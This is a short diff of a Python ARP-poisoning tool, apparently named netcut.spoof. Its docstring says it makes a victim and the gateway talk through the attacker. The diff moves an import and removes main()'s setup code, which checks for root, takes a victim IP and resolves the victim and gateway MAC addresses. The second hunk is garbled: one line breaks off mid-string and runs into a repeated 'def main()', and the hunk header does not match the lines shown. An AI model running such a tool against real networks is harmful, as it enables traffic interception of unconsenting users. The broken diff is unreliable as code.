@@ -1,7 +1,7 @@
 
 """ARP poisoning: make a victim and the gateway talk through us."""
-from .forward import Forwarding
 from __future__ import annotations
+from .forward import Forwarding
 
 import ipaddress
 import signal
@@ -44,22 +44,6 @@ def restore(net, dst_mac: str, dst_ip, claimed_ip, claimed_mac: str) -> None:
 
 
 def main() -> None:
-    require_root()
-    if len(sys.argv) not in (2, 3):
-        sys.exit("usage: sudo .venv/bin/python -m netcut.spoof <victim-ip> [forward]")
-    net = discover()
-    victim_ip = ipaddress.IPv4Address(sys.argv[1])
-
-    victim_mac = resolve_mac(victim_ip, net.iface)
-    if victim_mac is None:
-        sys.exit(f"no ARP reply from {victim_ip} - is it awake and on this subnet?")
-    gw_mac = resolve_mac(net.gateway, net.iface)
-    if gw_mac is None:
-        sys.exit(f"cannot resolve gateway {net.gateway}")
-    if victim_mac == gw_mac:
-        sys.exit("that is the gateway itself")
-
-    print(f"victdef main() -> None:
     require_root()
     if len(sys.argv) not in (2, 3):
         sys.exit("usage: sudo .venv/bin/python -m netcut.spoof <victim-ip> [forward]")
